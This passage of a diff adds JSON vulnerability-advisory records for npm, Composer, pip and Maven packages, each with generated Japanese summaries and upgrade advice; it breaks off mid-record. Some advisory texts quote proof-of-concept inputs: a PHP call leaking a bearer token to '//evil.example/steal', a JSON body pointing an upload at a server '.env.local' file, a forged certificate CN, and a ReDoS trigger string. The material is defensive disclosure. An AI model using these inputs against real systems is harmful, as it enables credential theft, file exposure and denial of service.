+                "vulnerable": ">= 8.0.0, < 8.23.0",
+                "patched": "8.23.0"
+              }
+            ],
+            "cwes": [
+              "CWE-400",
+              "CWE-770"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "ws 自動pong応答の蓄積によるメモリ枯渇DoS",
+        "summary_ja": "悪意のある相手が大量の Ping を送りつつ読み取りを止めると、自動送信される Pong が無制限にバッファされ、メモリ枯渇でプロセスが強制終了されます。",
+        "affected_ja": "npm の ws 5.2.8 未満、6.0.0 以上 6.2.7 未満、7.0.0 以上 7.5.14 未満、8.0.0 以上 8.23.0 未満",
+        "action_ja": "使用中の系統に応じて ws を 5.2.8、6.2.7、7.5.14、8.23.0 以降へ更新してください。暫定策としてレート制限が有効です。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-85393",
+      "cves": [
+        "CVE-2026-85393"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-2g46-22mc-6gwp",
+          "source": "ghsa",
+          "title": "node-forge: RSA PKCS#1 v1.5 signature forgery via extra elements in nested DigestAlgorithm",
+          "description": "### Summary RSASSA-PKCS1-v1_5 signature verification (`publicKey.verify()` with the default scheme, also used by X.509 certificate and PKCS#7 verification) ignored extra elements inside the nested DigestAlgorithm SEQUENCE of the DigestInfo. For RSA keys with a low public exponent (e=3) this allows signatures to be forged for an arbitrary message without the private key. This is an incomplete fix of CVE-2026-33894. Fixed in node-forge 1.4.1. ### Details In `lib/rsa.js`, `key.verify()` with the default `RSASSA-PKCS1-V1_5` scheme removes the padding, parses the recovered DigestInfo with `asn1.fromDer()` and checks it with `asn1.validate()` against `digestInfoValidator`. The fix for CVE-2026-33894 (GHSA-ppp5-5v6c-4jwp) added a check on the element count of the outer DigestInfo SEQUENCE only. `asn1.validate()` ignores extra children of the nested DigestAlgorithm SEQUENCE, so elements placed after the OID and NULL parameters were neither validated nor counted. They give an attacker a block of freely chosen bytes inside an accepted DigestInfo, enough to construct a signature that verifies for an arbitrary message without the private key when the public exponent is small (Bleichenbacher-style forgery). RFC 8017 section 8.2.2 verifies a signature by encoding the expected EMSA-PKCS1-v1_5 message and comparing it with the recovered one; section 9.2 defines the DigestInfo encoding. The fix adds `_encodeDigestInfo()`, which DER-encodes the expected DigestInfo from the digest algorithm OID…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-85393"
+          ],
+          "products": [
+            "npm:node-forge"
+          ],
+          "published": "2026-12-01T17:53:12Z",
+          "url": "https://github.com/advisories/GHSA-2g46-22mc-6gwp",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "node-forge",
+                "vulnerable": "<= 1.4.0",
+                "patched": "1.4.1"
+              }
+            ],
+            "cwes": [
+              "CWE-347"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "node-forge RSA PKCS#1 v1.5署名の偽造",
+        "summary_ja": "署名検証が DigestAlgorithm SEQUENCE 内の余分な要素を無視するため、公開指数が小さい（e=3 など）RSA 鍵では、秘密鍵なしで任意のメッセージの署名を偽造できます。X.509 証明書や PKCS#7 の検証にも影響します。CVE-2026-33894 の修正が不完全だったものです。",
+        "affected_ja": "npm の node-forge 1.4.0 以下",
+        "action_ja": "node-forge 1.4.1 以上へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-118513",
+      "cves": [
+        "CVE-2026-118513"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-5w3m-mfwg-9f8r",
+          "source": "ghsa",
+          "title": "Symfony: X509Authenticator and X509AuthenticationListener Read Escaped RFC 2253 Commas and Bare Slashes Inside a DN Value as RDN Boundaries",
+          "description": "### Description `X509Authenticator` extracts the user identifier from the Subject DN (Distinguished Name) that the web server passes in `$_SERVER['SSL_CLIENT_S_DN']`. The fix for CVE-2026-45063 anchored that extraction to an RDN (Relative Distinguished Name) boundary: ```php '#(?:^|[,/])\\s*(?:emailAddress|1\\.2\\.840\\.113549\\.1\\.9\\.1)=([^,/@]++@[^,/]++)#' ``` `(?:^|[,/])` is not escape-aware. The expression runs against an already serialized DN, so it cannot tell an RDN separator from a separator character that occurs inside a value. Both serializations a web server can emit are affected, in opposite directions. Under RFC 2253, used by Apache and by nginx's `$ssl_client_s_dn`, a comma inside a value is escaped as `\\,`, and the expression reads it as a separator regardless. A certificate whose single `CN` is `jdoe,emailAddress=admin@example.com`, issued to a holder whose genuine address is `jdoe@example.com`, serializes to: ``` CN=jdoe\\,emailAddress=admin@example.com,emailAddress=jdoe@example.com ``` RFC 2253 emits RDNs in reverse order, so the poisoned `CN` is scanned before the genuine `emailAddress` attribute and the authenticator returns `admin@example.com`. RFC 2253 does not treat `/` as a separator, so it leaves it bare inside a value, while the expression treats every `/` as one. A certificate whose single `CN` is `jdoe/emailAddress=admin@example.com` therefore authenticates as `admin@example.com` as well, with no `emailAddress` attribute needed. The legacy `X509_NAME_one…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-118513"
+          ],
+          "products": [
+            "composer:symfony/security-http",
+            "composer:symfony/security-http",
+            "composer:symfony/security-http",
+            "composer:symfony/security-http",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony"
+          ],
+          "published": "2026-12-01T21:28:47Z",
+          "url": "https://github.com/advisories/GHSA-5w3m-mfwg-9f8r",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "composer",
+                "name": "symfony/security-http",
+                "vulnerable": "< 5.4.56",
+                "patched": "5.4.56"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/security-http",
+                "vulnerable": ">= 6.0.0, < 6.4.50",
+                "patched": "6.4.50"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/security-http",
+                "vulnerable": ">= 7.0.0, < 7.4.23",
+                "patched": "7.4.23"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/security-http",
+                "vulnerable": ">= 8.0.0, < 8.1.11",
+                "patched": "8.1.11"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": "< 5.4.56",
+                "patched": "5.4.56"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 6.0.0, < 6.4.50",
+                "patched": "6.4.50"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 7.0.0, < 7.4.23",
+                "patched": "7.4.23"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 8.0.0, < 8.1.11",
+                "patched": "8.1.11"
+              }
+            ],
+            "cwes": [
+              "CWE-290"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "Symfony X509認証でDN解釈の誤りによるなりすまし",
+        "summary_ja": "X509Authenticator が DN 内でエスケープされたカンマや単独のスラッシュを RDN の区切りと誤解釈します。細工した CN を持つ証明書の保持者が、他のユーザー（例: 管理者のメールアドレス）として認証される可能性があります。",
+        "affected_ja": "symfony/security-http および symfony/symfony の 5.4.56 未満、6.x は 6.4.50 未満、7.x は 7.4.23 未満、8.x は 8.1.11 未満",
+        "action_ja": "5.4.56、6.4.50、7.4.23、8.1.11 のうち使用中の系統の修正版へ更新してください。X.509 クライアント証明書認証を使っている場合は特に優先してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-121971",
+      "cves": [
+        "CVE-2026-121971"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-gq53-v8w2-gjhj",
+          "source": "ghsa",
+          "title": "Symfony: ScopingHttpClient Sends the Credentials of Its Default Scope to Other Origins Through Network-Path References",
+          "description": "### Description `ScopingHttpClient` applies the options of a scope, such as `auth_bearer`, `auth_basic`, `headers` or `local_cert`, to the URLs that match that scope only. A relative URL is resolved against the `base_uri` of the default scope, and the options of that scope were merged before the URL was resolved. A network-path reference such as `//evil.example/steal` carries its own host: it resolves to a URL outside of the base URI's origin, which no scope matches, yet it kept the merged options, so the request was sent to that host with the credentials of the default scope. The absolute spelling of the same URL, `https://evil.example/steal`, gets none of them. ```php $client = ScopingHttpClient::forBaseUri(HttpClient::create(), 'https://api.example.com/', [ 'auth_bearer' => 'secret', ]); $client->request('GET', '//evil.example/steal'); // sent to evil.example with \"Authorization: Bearer secret\" ``` This is how `HttpClient::createForBaseUri()` builds its client, and how the scoped clients configured with a `base_uri` under `framework.http_client.scoped_clients` are built. An application is exposed when an attacker controls the beginning of a URL passed to such a client, for example a path taken from user input or a URL taken from a remote API response. The same happened for another port or a user-info part on the same host, and when the resolved URL matched another scope, the credentials of the default scope were sent instead of that scope's own. ### Resolution After resolv…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-121971"
+          ],
+          "products": [
+            "composer:symfony/http-client",
+            "composer:symfony/http-client",
+            "composer:symfony/http-client",
+            "composer:symfony/http-client",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony"
+          ],
+          "published": "2026-12-01T21:25:28Z",
+          "url": "https://github.com/advisories/GHSA-gq53-v8w2-gjhj",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "composer",
+                "name": "symfony/http-client",
+                "vulnerable": "< 5.4.56",
+                "patched": "5.4.56"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/http-client",
+                "vulnerable": ">= 6.0.0, < 6.4.50",
+                "patched": "6.4.50"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/http-client",
+                "vulnerable": ">= 7.0.0, < 7.4.23",
+                "patched": "7.4.23"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/http-client",
+                "vulnerable": ">= 8.0.0, < 8.1.11",
+                "patched": "8.1.11"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": "< 5.4.56",
+                "patched": "5.4.56"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 6.0.0, < 6.4.50",
+                "patched": "6.4.50"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 7.0.0, < 7.4.23",
+                "patched": "7.4.23"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 8.0.0, < 8.1.11",
+                "patched": "8.1.11"
+              }
+            ],
+            "cwes": [
+              "CWE-200",
+              "CWE-522"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "Symfony ScopingHttpClientが別ホストへ認証情報を送信",
+        "summary_ja": "ScopingHttpClient に //evil.example/steal のようなネットワークパス参照を渡すと、既定スコープの認証情報（Bearer トークンや Basic 認証など）が別ホストへ送られます。URL の先頭を攻撃者が制御できるアプリケーションで、認証情報が漏えいします。",
+        "affected_ja": "symfony/http-client および symfony/symfony の 5.4.56 未満、6.x は 6.4.50 未満、7.x は 7.4.23 未満、8.x は 8.1.11 未満",
+        "action_ja": "5.4.56、6.4.50、7.4.23、8.1.11 のうち使用中の系統の修正版へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-118515",
+      "cves": [
+        "CVE-2026-118515"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-h38r-xrmh-cwhr",
+          "source": "ghsa",
+          "title": "Symfony: The Serializer Builds UploadedFile Objects From Request Data, Letting a Client Point an Upload at Any Server File",
+          "description": "### Description `DataUriNormalizer` builds `\\SplFileInfo`, `\\SplFileObject` and `Symfony\\Component\\HttpFoundation\\File\\File` objects from data URIs, for those exact types only. A property typed with a subclass of them, like `UploadedFile`, was left to `ObjectNormalizer`, which instantiated it through its constructor from the denormalized data, path, original name and `test` flag included. With `#[MapRequestPayload]` and a DTO holding an `UploadedFile` property, which is how uploads are mapped in Symfony 8.1, a request needs no upload at all to make the application handle any file of the server as one: ```json {\"name\": \"x\", \"image\": {\"path\": \"/path/to/project/.env.local\", \"originalName\": \"a.png\", \"test\": true}} ``` The same works with a form body, and with any code that deserializes untrusted data into a type holding such a property, on every maintained branch. `test: true` makes `UploadedFile::isValid()` skip `is_uploaded_file()` and `move()` fall back to `rename()`; code that reads the file without calling `isValid()` does not even need it. Depending on what the application does with the upload, this exposes any file readable by PHP, for instance when uploads are stored and served back, moves any such file when `move()` is called as the upload documentation shows, and reveals whether a path exists. `Assert\\File` does not prevent it, since it validates the real server file. ### Resolution `DataUriNormalizer` now handles every subclass of `\\SplFileInfo` as well: it passes thro…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-118515"
+          ],
+          "products": [
+            "composer:symfony/serializer",
+            "composer:symfony/serializer",
+            "composer:symfony/serializer",
+            "composer:symfony/serializer",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony",
+            "composer:symfony/symfony"
+          ],
+          "published": "2026-12-01T21:17:23Z",
+          "url": "https://github.com/advisories/GHSA-h38r-xrmh-cwhr",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "composer",
+                "name": "symfony/serializer",
+                "vulnerable": "< 5.4.56",
+                "patched": "5.4.56"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/serializer",
+                "vulnerable": ">= 6.0.0, < 6.4.50",
+                "patched": "6.4.50"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/serializer",
+                "vulnerable": ">= 7.0.0, < 7.4.23",
+                "patched": "7.4.23"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/serializer",
+                "vulnerable": ">= 8.0.0, < 8.1.11",
+                "patched": "8.1.11"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": "< 5.4.56",
+                "patched": "5.4.56"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 6.0.0, < 6.4.50",
+                "patched": "6.4.50"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 7.0.0, < 7.4.23",
+                "patched": "7.4.23"
+              },
+              {
+                "ecosystem": "composer",
+                "name": "symfony/symfony",
+                "vulnerable": ">= 8.0.0, < 8.1.11",
+                "patched": "8.1.11"
+              }
+            ],
+            "cwes": [
+              "CWE-73"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "Symfony Serializer経由で任意のサーバーファイルを参照",
+        "summary_ja": "UploadedFile 型のプロパティを持つ DTO を #[MapRequestPayload] などで逆シリアル化すると、リクエストでサーバー上の任意のファイルパスを指定できます。アプリケーションの処理によっては、PHP が読めるファイルの露出、move() による移動、パスの存在確認が可能になります。",
+        "affected_ja": "symfony/serializer および symfony/symfony の 5.4.56 未満、6.x は 6.4.50 未満、7.x は 7.4.23 未満、8.x は 8.1.11 未満",
+        "action_ja": "5.4.56、6.4.50、7.4.23、8.1.11 のうち使用中の系統の修正版へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140252",
+      "cves": [
+        "CVE-2026-140252"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-25mm-r35j-6hgm",
+          "source": "ghsa",
+          "title": "node-tar UnpackSync never completes sync-stream extraction after any failing entry (PEND/UNPEND imbalance)",
+          "description": "### Summary When node-tar's synchronous stream extraction (`tar.x({ sync: true })` without the `file` option, or a directly-constructed `UnpackSync` stream) processes any archive entry that fails, the stream never emits `end`, `finish`, or `close`. A single failing entry, for example a hardlink whose target does not exist (one 512-byte entry), emits a `TAR_ENTRY_ERROR` warning and then hangs the stream. Consumers that await stream completion hang indefinitely on hostile or merely damaged input, with no error to catch because the warning is non-fatal by design. ### Details `Unpack` (async) brackets each entry's filesystem work with `[PEND]()` / `[UNPEND]()` to hold the stream open until every entry settles; `[MAYBECLOSE]` emits completion only when `PENDING === 0`: ```ts // src/unpack.ts:244-246 [MAYBECLOSE]() { if (this[ENDED] && this[PENDING] === 0) { /* emit prefinish/finish/end */ } } // src/unpack.ts:436-447 (inherited by UnpackSync) [ONERROR](er, entry) { if (er.name === 'CwdError') this.emit('error', er) else { this.warn('TAR_ENTRY_ERROR', er, { entry }); this[UNPEND](); entry.resume() } // PENDING-- } // src/unpack.ts:728-729 async CHECKFS pends... [CHECKFS](entry) { this[PEND](); ... } ``` `UnpackSync[CHECKFS]` (src/unpack.ts:901) performs the same work but never calls `[PEND]()`, yet `UnpackSync` does not override `[ONERROR]`, so it inherits the async handler that unconditionally calls `[UNPEND]()` on any non-`CwdError` entry failure. A single failing entry therefore…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-140252"
+          ],
+          "products": [
+            "npm:tar"
+          ],
+          "published": "2026-12-01T19:27:34Z",
+          "url": "https://github.com/advisories/GHSA-25mm-r35j-6hgm",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "tar",
+                "vulnerable": ">= 7.5.22, < 8.0.0",
+                "patched": "8.0.0"
+              }
+            ],
+            "cwes": [
+              "CWE-667",
+              "CWE-696",
+              "CWE-911"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "node-tar 同期ストリーム展開が失敗後に完了しない",
+        "summary_ja": "tar.x({ sync: true }) をファイル指定なしで使う同期ストリーム展開では、失敗するエントリが1つあるだけで end/finish/close が発行されず、処理が止まります。存在しないリンク先を指すハードリンク1件のような細工アーカイブでも発生し、完了を待つ処理が無期限に停止します。",
+        "affected_ja": "npm の tar 7.5.22 以上 8.0.0 未満",
+        "action_ja": "tar 8.0.0 以上へ更新してください。",
+        "priority": "中",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140095",
+      "cves": [
+        "CVE-2026-140095"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-3qgw-g8j9-rcg4",
+          "source": "ghsa",
+          "title": "python-semver: Super-quadratic ReDoS in _LAST_NUMBER via attacker-controlled version strings",
+          "description": "## Summary `python-semver/python-semver` is the Python Semantic Versioning library published on PyPI as `semver`. At `src/semver/version.py:95` it defines: ```python _LAST_NUMBER = re.compile(r\"(?:[^\\d]*(\\d+)[^\\d]*)+\") ``` The pattern is used by `bump_build()` to find and increment the last numeric component of a version string's build metadata. Its outer repeated group `(?:[^\\d]*(\\d+)[^\\d]*)+` contains two unbounded `[^\\d]*` quantifiers plus `\\d+`, and adjacent repetitions can consume the same run of non-digit characters. When the build metadata is a long alphabetic string with no digits, the engine must try an enormous number of ways to divide that run among the quantifiers before the overall match fails, producing super-quadratic catastrophic backtracking, a CWE-1333 (Inefficient Regular Expression Complexity / ReDoS) condition. The vulnerability is reachable end to end through the public API `semver.Version.parse(\"1.0.0+\" + \"a\" * N).bump_build()`: the library's `BUILD_IDENTIFIER` rule is `[0-9a-zA-Z-]+`, so an arbitrarily long all-letter build identifier parses successfully and is then passed to the vulnerable search. The untrusted input surface is any version string supplied by an external party: package manifests and dependency constraints, version validation in CI and release pipelines, registry metadata, SBOM imports, update-check services, and multi-tenant version-policy validation. A roughly 32 KB build identifier blocks the parsing process for about 15 seconds, and…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-140095"
+          ],
+          "products": [
+            "pip:semver"
+          ],
+          "published": "2026-12-01T19:08:01Z",
+          "url": "https://github.com/advisories/GHSA-3qgw-g8j9-rcg4",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "pip",
+                "name": "semver",
+                "vulnerable": "<= 3.1.2",
+                "patched": "3.1.3"
+              }
+            ],
+            "cwes": [
+              "CWE-1333"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "python-semver bump_build()の正規表現によるReDoS",
+        "summary_ja": "bump_build() が使う正規表現が破滅的なバックトラックを起こします。数字を含まない長いビルドメタデータ（約32KBで約15秒）を持つバージョン文字列を渡すと、処理が長時間ブロックされます。外部から版文字列を受け取る処理が影響を受けます。",
+        "affected_ja": "pip の semver 3.1.2 以下",
+        "action_ja": "semver 3.1.3 以上へ更新してください。",
+        "priority": "中",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-139998",
+      "cves": [
+        "CVE-2026-139998"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-x8j4-g9rr-8j87",
+          "source": "ghsa",
+          "title": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling",
+          "description": "A vulnerability in React Router’s route matching may cause excessive CPU consumption when processing specially crafted paths, potentially resulting in denial of service. **Affected Modes:** Declarative, Data, Framework, RSC Data (unstable), and RSC Framework (unstable). Impact may occur in the browser or on the server, depending on where route matching runs.",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-139998"
+          ],
+          "products": [
+            "npm:react-router",
+            "npm:react-router"
+          ],
+          "published": "2026-12-01T18:28:24Z",
+          "url": "https://github.com/advisories/GHSA-x8j4-g9rr-8j87",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "react-router",
+                "vulnerable": ">= 6.0.0, < 7.18.3",
+                "patched": "7.18.3"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "react-router",
+                "vulnerable": ">= 8.0.0, < 8.3.1",
+                "patched": "8.3.1"
+              }
+            ],
+            "cwes": [
+              "CWE-400",
+              "CWE-1333"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "React Router パスマッチングの多項式時間ReDoS",
+        "summary_ja": "matchPath と matchRoutes の末尾スラッシュ処理が、細工されたパスで過大な CPU 時間を消費し、DoS につながる可能性があります。ルートマッチングがブラウザとサーバーのどちらで動くかにより、影響先が変わります。",
+        "affected_ja": "npm の react-router 6.0.0 以上 7.18.3 未満、および 8.0.0 以上 8.3.1 未満",
+        "action_ja": "react-router を 7.18.3 または 8.3.1 以上へ更新してください。",
+        "priority": "中",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140008",
+      "cves": [
+        "CVE-2026-140008"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-cf2h-pxjq-68xw",
+          "source": "ghsa",
+          "title": "minimatch: Quadratic compile time for long wildcard patterns (regression in 11.0.0 `mergeRows`)",
+          "description": "**Summary.** `mergeRows()` (`src/index.ts` ~813-852, introduced in 2e1d896) iterates every part position and, for each row with a wildcard there, copies and joins the whole row to build a Map key. For a pattern made of many wildcard-only path parts this is quadratic in the number of parts, even with a single row. It runs in `new Minimatch`, so any uncached pattern pays it. **Measured** on 11.0.6 with a pattern of `*` parts joined by `/`: 1000 parts 22 ms, 2000 parts 72 ms, 4000 parts 190 ms, 8000 parts 805 ms (about 4× per doubling). Extrapolated to the 64 KB pattern limit (~32,000 parts), one compile blocks for roughly 13 s. A leading brace group of distinct words multiplies the rows and the cost. **Suggested fix.** Build merge keys incrementally (or hash per position) instead of joining the full row at each position, or skip merging when there is only one row; and count the work against `braceExpandMax` or a new limit.",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-140008"
+          ],
+          "products": [
+            "npm:minimatch"
+          ],
+          "published": "2026-12-01T18:00:15Z",
+          "url": "https://github.com/advisories/GHSA-cf2h-pxjq-68xw",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "minimatch",
+                "vulnerable": ">= 11.0.0, <= 11.0.6",
+                "patched": "11.0.7"
+              }
+            ],
+            "cwes": [
+              "CWE-407"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "minimatch 長いワイルドカードで2次時間のコンパイル",
+        "summary_ja": "11.0.0 で導入された mergeRows() が、ワイルドカードだけのパス要素が多いパターンで2乗時間になります。64KB 上限のパターンでは1回のコンパイルで約13秒ブロックされるとされ、外部入力のパターンを扱う場合は DoS の恐れがあります。",
+        "affected_ja": "npm の minimatch 11.0.0 以上 11.0.6 以下",
+        "action_ja": "minimatch 11.0.7 以上へ更新してください。",
+        "priority": "中",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140010",
+      "cves": [
+        "CVE-2026-140010"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-9wmg-23wv-h297",
+          "source": "ghsa",
+          "title": "HTML Minifier Next: Regular expressions in `minify()` cause O(n²) backtracking on ignored and custom-fragment content",
+          "description": "## Summary html-minifier-next finds the last HTML tag inside htmlmin:ignore blocks with the expression /[\\s\\S]* ` and ` ` (64 KB: about 3.3 s). ## Affected component and version - Repository: `j9t/html-minifier-next` - Affected version(s): Affected version(s): all releases up to and including 9.1.1 - Component: src/htmlminifier.js:691 (`RE_LAST_HTML_TAG`), :1795 (exec on `htmlmin:ignore` content, requires `collapseWhitespace`); src/htmlminifier.js:1279 (whitespace split of `ignoreCustomFragments` matches, default options) - Status: the vulnerable expression is present at the referenced revision; no fix was identified at the time of reporting. html-minifier is affected as well: The custom-fragment issue dates back to html-minifier 3.1.1, and 5.0.0, rebuilt on HTML Minifier Next 9.1.1, carries both. ## Reproduction input minify() on a document containing a large htmlmin:ignore block whose content is plain text with no ' `, minify() with default options. n=8000: 67 ms · n=16000: 206 ms · n=32000: 840 ms · n=64000: 3332 ms The lazy `[\\s\\S]?` retries `(\\s)$` across the whole whitespace run at each step. ## Impact A modest attacker-controlled input drives superlinear or unbounded regular-expression backtracking (or recursive stack exhaustion), occupying a CPU core for seconds to minutes and enabling denial of service against the affected service or library consumer. ## Suggested fix Replace the ambiguous expression with an unambiguous, linear-time equivalent (bounded character clas…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-140010"
+          ],
+          "products": [
+            "npm:html-minifier-next",
+            "npm:html-minifier"
+          ],
+          "published": "2026-12-01T17:56:57Z",
+          "url": "https://github.com/advisories/GHSA-9wmg-23wv-h297",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "html-minifier-next",
+                "vulnerable": "<= 9.1.1",
+                "patched": "9.1.2"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "html-minifier",
+                "vulnerable": ">= 3.1.1, < 5.0.1",
+                "patched": "5.0.1"
+              }
+            ],
+            "cwes": [
+              "CWE-1333"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "HTML Minifier Next 正規表現のO(n²)バックトラック",
+        "summary_ja": "minify() 内の正規表現が、htmlmin:ignore ブロックやカスタムフラグメントの内容に対して2乗時間のバックトラックを起こします。細工した入力（64KBで約3.3秒）で CPU を占有でき、DoS につながります。",
+        "affected_ja": "npm の html-minifier-next 9.1.1 以下、html-minifier 3.1.1 以上 5.0.1 未満",
+        "action_ja": "html-minifier-next 9.1.2 以上、html-minifier 5.0.1 以上へ更新してください。",
+        "priority": "中",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-63194",
+      "cves": [
+        "CVE-2026-63194"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-pmw7-2mfv-4592",
+          "source": "ghsa",
+          "title": "Bahmni-Core: Path traversal enables arbitrary file write via admin CSV import",
+          "description": "### Impact Insufficient validation of input paths during the admin CSV import process allows for potential arbitrary file write. ### Patches Patches should be applied to bahmnicore-omod versions 0.93 and above. ### Workarounds 1. On the ingress-controller or proxy block/restrict access to /openmrs/ws/rest/v1/bahmnicore/admin/upload/* onto trusted IP addresses. 2. Until application of the patched version, remove access to Bahmni frontend \"Admin Page\" and also review list of user access, although the backend API is still exposed. 3. Audit Access: Review and restrict access to the Admin CSV import to only essential personnel. 4. Monitor Logs: Closely monitor system and application logs for unusual activity, particularly around data-access and file-upload endpoints.",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-63194"
+          ],
+          "products": [
+            "maven:org.bahmni.module:bahmnicore-omod",
+            "maven:org.bahmni.module:bahmnicore-omod"
+          ],
+          "published": "2026-12-01T17:30:00Z",
+          "url": "https://github.com/advisories/GHSA-pmw7-2mfv-4592",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "maven",
+                "name": "org.bahmni.module:bahmnicore-omod",
+                "vulnerable": "< 0.93.1",
+                "patched": "0.93.1"
+              },
+              {
+                "ecosystem": "maven",
+                "name": "org.bahmni.module:bahmnicore-omod",
+                "vulnerable": ">= 1.0.0, < 2.0.1",
+                "patched": "2.0.1"
+              }
+            ],
+            "cwes": [
+              "CWE-22"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "Bahmni-Core 管理CSVインポートのパストラバーサル",
+        "summary_ja": "管理画面の CSV インポートで入力パスの検証が不十分なため、任意のファイル書き込みにつながる可能性があります。",
+        "affected_ja": "bahmnicore-omod 0.93.1 未満、および 1.0.0 以上 2.0.1 未満",
+        "action_ja": "bahmnicore-omod 0.93.1 または 2.0.1 以降へ更新してください。更新までは /openmrs/ws/rest/v1/bahmnicore/admin/upload/* を信頼できる IP のみに制限し、管理者権限を見直してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-63192",
+      "cves": [
+        "CVE-2026-63192"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-cg9w-r5g6-cxq5",
+          "source": "ghsa",
+          "title": "Bahmni-Core: High Risk Patient Search is Vulnerable to SQL Injection",
